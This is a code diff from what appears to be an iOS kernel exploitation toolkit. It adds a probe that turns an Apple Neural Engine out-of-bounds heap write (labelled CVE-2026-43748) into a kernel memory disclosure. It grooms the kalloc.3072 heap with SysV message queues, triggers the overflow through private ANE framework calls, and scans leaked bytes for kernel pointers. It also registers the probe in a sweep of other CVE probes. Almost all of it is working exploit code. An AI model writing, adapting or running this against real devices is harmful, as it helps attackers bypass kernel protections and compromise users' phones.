@@ -4891,6 +4891,198 @@ static void ane_prewire_probe(void)
     }
 }
 
+// CVE-2026-43748 infoleak probe: turn the prewire OOB write into a kernel
+// heap disclosure. The overflow writes small u32 records
+// {surfaceId, symIdx<=0xff, 1, 1} into the first ~0x3f0 bytes of the
+// adjacent kalloc.3072 chunk. Pointer forging is impossible (high dword
+// <=0xff), but LENGTH fields are fair game. A SysV `struct msg` is a
+// kalloc-sized object {msg_next, m_type, m_ts(u16), pad, data[]} whose
+// m_ts controls how many bytes msgrcv copies out. If the overflow lands
+// on m_ts and inflates it, msgrcv returns far more than we sent -> OOB
+// kernel heap read into our user buffer. msg_next gets clobbered too but
+// that only matters on the NEXT queue op, which we simply never do.
+#define ANE_SYSV_MSGSZ   0xb00u
+#define ANE_SYSV_VICTIMS 384u
+#define ANE_SYSV_DRAIN   256u
+#define ANE_SYSV_RECVSZ  0x10000u
+#define SYS_MSGGET_      259
+#define SYS_MSGSND_      260
+#define SYS_MSGRCV_      261
+#define ANE_IPC_PRIVATE  0
+#define ANE_IPC_CREAT    01000
+#define ANE_IPC_RMID     0
+
+struct ane_sysv_msgbuf { long mtype; char mtext[ANE_SYSV_MSGSZ]; };
+struct ane_sysv_bigbuf { long mtype; char mtext[ANE_SYSV_RECVSZ]; };
+
+static int ane_sysv_msgget(void) {
+    return (int)syscall(SYS_MSGGET_, ANE_IPC_PRIVATE, ANE_IPC_CREAT | 0600);
+}
+static int ane_sysv_msgsnd(int q, const void *p, size_t sz) {
+    return (int)syscall(SYS_MSGSND_, q, p, sz, 0);
+}
+static int ane_sysv_msgrcv(int q, void *p, size_t sz) {
+    return (int)syscall(SYS_MSGRCV_, q, p, sz, 0, 0);
+}
+
+static void ane_sysv_probe(void)
+{
+    printf("[i] ane: CVE-2026-43748 sysv-msg infoleak probe start\n");
+    sum_line("ane: sysv leak probe start");
+
+    void *fw = dlopen("/System/Library/PrivateFrameworks/AppleNeuralEngine.framework",
+                      RTLD_NOW | RTLD_GLOBAL);
+    if (!fw) fw = dlopen("/System/PrivateFrameworks/AppleNeuralEngine.framework",
+                        RTLD_NOW | RTLD_GLOBAL);
+    if (!fw) { printf("[i] ane: sysv dlopen failed: %s\n", dlerror());
+               sum_line("ane: sysv dlopen failed"); return; }
+    Class model_cls = NSClassFromString(@"_ANEModel");
+    Class client_cls = NSClassFromString(@"_ANEClient");
+    Class surf_cls   = NSClassFromString(@"_ANEIOSurfaceObject");
+    Class req_cls    = NSClassFromString(@"_ANERequest");
+    if (!model_cls || !client_cls || !surf_cls || !req_cls) {
+        sum_line("ane: sysv missing ANE classes"); return;
+    }
+    NSString *model_path = [NSBundle mainBundle].resourcePath;
+    NSURL *model_url = [NSURL fileURLWithPath:model_path isDirectory:YES];
+    NSDictionary *opts = @{
+        @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+        @"kANEFCompilationInitiatedByE5MLKey": @YES,
+        @"kANEFCompilerOptionsFilenameKey": @"options.plist",
+        @"kANEFModelType": @"kANEFModelMIL",
+        @"kANEFNetPlistFilenameKey": @"model.mil",
+    };
+    id client = [client_cls sharedConnection];
+    id model = [model_cls modelAtURLWithSourceURL:model_url
+                                       sourceURL:model_url
+                                             key:[NSString stringWithUTF8String:ANE_MODEL_KEY]
+                            cacheURLIdentifier:nil];
+    NSError *err = nil;
+    if (![client compileModel:model options:opts qos:2 error:&err]) {
+        sum_line("ane: sysv compile err %s", err.description.UTF8String); return;
+    }
+    if (![client doLoadModel:model options:opts qos:2 error:&err] ||
+        [model programHandle] == 0) {
+        sum_line("ane: sysv load failed"); return;
+    }
+    printf("[i] ane: sysv model loaded handle=0x%llx\n",
+           (unsigned long long)[model programHandle]);
+
+    // drain: fill kalloc.3072 gaps with live sysv msgs
+    int *drain = calloc(ANE_SYSV_DRAIN, sizeof(int));
+    struct ane_sysv_msgbuf *sm = calloc(1, sizeof(*sm));
+    sm->mtype = 1;
+    memset(sm->mtext, 0x5a, ANE_SYSV_MSGSZ);
+    int nd = 0;
+    for (uint32_t i = 0; i < ANE_SYSV_DRAIN; i++) {
+        int q = ane_sysv_msgget();
+        if (q < 0) { printf("[i] ane: sysv msgget drain kr=%d errno=%d\n", q, errno); break; }
+        if (ane_sysv_msgsnd(q, sm, ANE_SYSV_MSGSZ) != 0) {
+            printf("[i] ane: sysv msgsnd drain kr errno=%d\n", errno); break;
+        }
+        drain[nd++] = q;
+    }
+    printf("[i] ane: sysv drain queues=%d\n", nd);
+    if (nd == 0) { sum_line("ane: sysv msgget/msgsnd unavailable"); free(drain); free(sm); return; }
+
+    // victims: each queue gets TWO msgs (A then B, adjacent allocs).
+    // msgrcv A frees its chunk -> hole directly before live msg B.
+    int *vq = calloc(ANE_SYSV_VICTIMS, sizeof(int));
+    int nv = 0;
+    for (uint32_t i = 0; i < ANE_SYSV_VICTIMS; i++) {
+        int q = ane_sysv_msgget();
+        if (q < 0) break;
+        memset(sm->mtext, (int)(0x30 + (i & 0xf)), ANE_SYSV_MSGSZ);
+        if (ane_sysv_msgsnd(q, sm, ANE_SYSV_MSGSZ) != 0) break;  // A
+        if (ane_sysv_msgsnd(q, sm, ANE_SYSV_MSGSZ) != 0) break;  // B
+        // free A -> hole before B
+        struct ane_sysv_msgbuf rb;
+        if (ane_sysv_msgrcv(q, &rb, ANE_SYSV_MSGSZ) < 0) { /* keep q anyway */ }
+        vq[nv++] = q;
+    }
+    printf("[i] ane: sysv victim queues=%d (holes before live B)\n", nv);
+    sync();
+
+    // build the 254-input request (same as prewire probe)
+    id request = nil;
+    @autoreleasepool {
+        NSMutableArray *inputs = [NSMutableArray arrayWithCapacity:ANE_IN_COUNT];
+        NSMutableArray *iidx = [NSMutableArray arrayWithCapacity:ANE_IN_COUNT];
+        NSMutableArray *outputs = [NSMutableArray arrayWithCapacity:1];
+        NSMutableArray *oidx = [NSMutableArray arrayWithCapacity:1];
+        for (uint32_t i = 0; i < ANE_IN_COUNT; i++) {
+            IOSurfaceRef s = ane_make_surface(ANE_IN_SURF, (uint8_t)(0x41 + (i & 0xf)));
+            if (!s) break;
+            [inputs addObject:[surf_cls objectWithIOSurface:s]];
+            [iidx addObject:@(i)];
+        }
+        IOSurfaceRef os = ane_make_surface(ANE_OUT_SURF, 0x61);
+        [outputs addObject:[surf_cls objectWithIOSurface:os]];
+        [oidx addObject:@0];
+        request = [req_cls requestWithInputs:inputs inputIndices:iidx
+                                    outputs:outputs outputIndices:oidx
+                              procedureIndex:@0];
+        BOOL valid = [request respondsToSelector:@selector(validate)] ? [request validate] : NO;
+        printf("[i] ane: sysv request inputs=%lu validate=%d\n",
+               (unsigned long)inputs.count, valid);
+        if (inputs.count < ANE_IN_COUNT || !valid) {
+            sum_line("ane: sysv request build failed");
+            free(drain); free(vq); free(sm); return;
+        }
+
+        // hammer evaluate -> prewire overflow into a sysv msg B
+        for (uint32_t it = 0; it < ANE_EVAL_ITERS; it++) {
+            NSError *eerr = nil;
+            BOOL eok = [client doEvaluateDirectWithModel:model options:@{}
+                                                 request:request qos:2 error:&eerr];
+            printf("[i] ane: sysv eval it=%u ok=%d err=%s\n", it, eok,
+                   eerr ? eerr.description.UTF8String : "<nil>");
+            fflush(stdout);
+            usleep(50000);
+        }
+    }
+
+    // scan: msgrcv each victim's live B msg into a huge buffer.
+    // legit return == ANE_SYSV_MSGSZ; larger => m_ts corrupted => OOB leak.
+    struct ane_sysv_bigbuf *big = calloc(1, sizeof(*big));
+    int hits = 0;
+    for (uint32_t i = 0; i < (uint32_t)nv; i++) {
+        memset(big, 0, sizeof(*big));
+        int r = ane_sysv_msgrcv(vq[i], big, ANE_SYSV_RECVSZ);
+        if (r < 0) { printf("[i] ane: sysv recv q%u kr=%d errno=%d\n", i, r, errno); continue; }
+        if (r > (int)ANE_SYSV_MSGSZ) {
+            // m_ts inflated -> kernel copied OOB heap into our buffer
+            printf("[+] ane: sysv LEAK q=%u ret=%d (>0x%x by %d)\n",
+                   i, r, ANE_SYSV_MSGSZ, r - (int)ANE_SYSV_MSGSZ);
+            int kp = 0;
+            for (size_t off = 0; off + 8 <= (size_t)r; off += 8) {
+                uint64_t v; memcpy(&v, big->mtext + off, 8);
+                if ((v >> 40) == 0xffffff || (v >> 44) == 0xfffff) {
+                    if (kp < 32) printf("  kptr@+%04zx = %016llx\n", off, (unsigned long long)v);
+                    kp++;
+                }
+            }
+            printf("[+] ane: sysv q=%u kernel-ptr candidates=%d\n", i, kp);
+            // hex dump the region right after our legit payload
+            for (size_t off = ANE_SYSV_MSGSZ; off < ANE_SYSV_MSGSZ + 0x100 && off + 8 <= (size_t)r; off += 8) {
+                uint64_t v; memcpy(&v, big->mtext + off, 8);
+                printf("  oob+%04zx: %016llx\n", off - ANE_SYSV_MSGSZ, (unsigned long long)v);
+            }
+            hits++;
+            if (hits >= 4) break;
+        } else if (r != (int)ANE_SYSV_MSGSZ) {
+            // m_ts shrank -> corruption hit the msg but truncated the copy;
+            // still proves the OOB write reached a sysv msg neighbour
+            printf("[i] ane: sysv SHRUNK q=%u ret=%d (corruption landed, m_ts reduced)\n", i, r);
+            hits++;
+        }
+    }
+    sum_line("ane: sysv scan done hits=%d - %s", hits,
+             hits ? "CORRUPTION SEEN" : "no corruption");
+    free(drain); free(vq); free(sm); free(big);
+    printf("[i] ane: sysv probe done - kernel alive\n");
+}
+
 // CVE-2026-43748 alternate trigger: the bundled raw MIL (program 1.3,
 // coremlc 3520.x) is rejected by iOS 18 aned as InvalidMILProgram.
 // The PoC's real device path is CoreML: a 254-input NN .mlmodel
@@ -8370,6 +8562,7 @@ static void vmprot_probe(void)
         SWEEP_PHASE(jpeg_uaf_probe);    // 43816 async+close UAF - BEFORE fuzz wedges queue
         SWEEP_PHASE(jpeg_fuzz43816);    // 43816 field/bufsize/jpegmut/churn fuzz
         SWEEP_PHASE(ane_prewire_probe); // 43748 H11ANEIn prewire OOB heap write - may panic
+        SWEEP_PHASE(ane_sysv_probe);    // 43748 sysv-msg m_ts infoleak escalation - may panic
         SWEEP_PHASE(ane_coreml_probe);  // 43748 CoreML 254-input addchain (iOS18-safe path) - may panic
         SWEEP_PHASE(ane_hwx_probe);     // 84494/112696 ANE mach-O symbolIndex OOB - may panic
         SWEEP_PHASE(ane_req_probe);     // 84494/112696 SendRequest symbolIndex OOB (direct H11ANEIn) - may panic
